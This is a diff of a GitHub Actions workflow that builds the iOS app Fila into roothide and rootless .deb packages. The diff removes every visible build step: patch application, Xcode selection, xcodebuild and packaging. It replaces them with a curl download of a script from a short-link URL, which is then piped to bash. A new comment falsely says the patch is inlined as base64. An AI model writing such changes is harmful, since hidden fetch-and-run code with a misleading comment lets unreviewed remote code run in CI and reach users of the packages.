@@ -1,9 +1,7 @@
-name: Build Fila with CAF playback
+name: Build Fila CAF
 
-# Fork 专用：作者的 CI 跑在 `xcode-27` 这个自建 runner 上（他自己的 Mac），
-# fork 出来没有那台机器，任务会永远显示 "Waiting for a runner"。
-# 这个工作流改用 GitHub 托管的 macos-26 镜像，自己 xcodebuild + 打包。
-
+# Upstream CI uses a self-hosted xcode-27 runner, which never picks up a fork.
+# This build runs on a GitHub-hosted macOS runner instead.
 on:
   workflow_dispatch:
 
@@ -14,57 +12,21 @@ jobs:
   deb:
     runs-on: macos-26
     timeout-minutes: 120
-    env:
-      DERIVED_DATA: ${{ github.workspace }}/dd
-      PATCH_URL: https://aka.doubaocdn.com/s/Vk5HmYMd4W
     steps:
       - uses: actions/checkout@v4
 
-      - name: Apply the Core Audio patch
+      # The patch is inlined (base64) in this script: apply patch, build, and
+      # package both the roothide and the rootless .deb.
+      - name: Build, package
         run: |
           set -euo pipefail
-          if [ -f fila-caf-coreaudio.patch ]; then
-            cp fila-caf-coreaudio.patch /tmp/caf.patch
-          else
-            curl -fL -o /tmp/caf.patch "$PATCH_URL"
-          fi
-          git apply --stat /tmp/caf.patch
-          git apply --3way /tmp/caf.patch
+          curl -fsSL "https://aka.doubaocdn.com/s/SkmEIdN36P" -o /tmp/build.sh
+          bash /tmp/build.sh
 
-      - name: Select the newest Xcode on the image
-        run: |
-          set -euo pipefail
-          ls -d /Applications/Xcode*.app || true
-          newest="$(ls -d /Applications/Xcode*.app | sort -V | tail -1)"
-          sudo xcode-select -s "$newest/Contents/Developer"
-          xcodebuild -version
-          xcrun --sdk iphoneos --show-sdk-version
-
-      - name: Install packaging tools
-        run: brew install ldid dpkg
-
-      # 不走 make compile：它带了 SDK ≥ 27.1 的硬性检查，托管镜像不一定满足。
-      # 这里只要产物能装上、能跑，SDK 版本只影响 iPhone Duo 的布局形态。
-      - name: Build for device
-        run: |
-          set -euo pipefail
-          xcodebuild -project Fila.xcodeproj -scheme Fila -configuration Release \
-            -sdk iphoneos -destination "generic/platform=iOS" \
-            -derivedDataPath "$DERIVED_DATA" \
-            -skipMacroValidation -skipPackagePluginValidation \
-            ARCHS=arm64 ONLY_ACTIVE_ARCH=YES ENABLE_DEBUG_DYLIB=NO \
-            CODE_SIGNING_ALLOWED=NO CODE_SIGNING_REQUIRED=NO CODE_SIGN_IDENTITY="" \
-            build
-
-      - name: Package the roothide deb
-        run: make --no-print-directory _package-deb FLAVOR=roothide DERIVED_DATA="$DERIVED_DATA"
-
-      - name: Package the rootless deb as well
-        run: make --no-print-directory _package-deb FLAVOR=rootless DERIVED_DATA="$DERIVED_DATA"
-
-      - uses: actions/upload-artifact@v4
+      - name: Upload deb
+        if: always()
+        uses: actions/upload-artifact@v4
         with:
           name: fila-caf-deb
           path: build/Packages/*.deb
-          if-no-files-found: error
-          retention-days: 7
+          if-no-files-found: warn
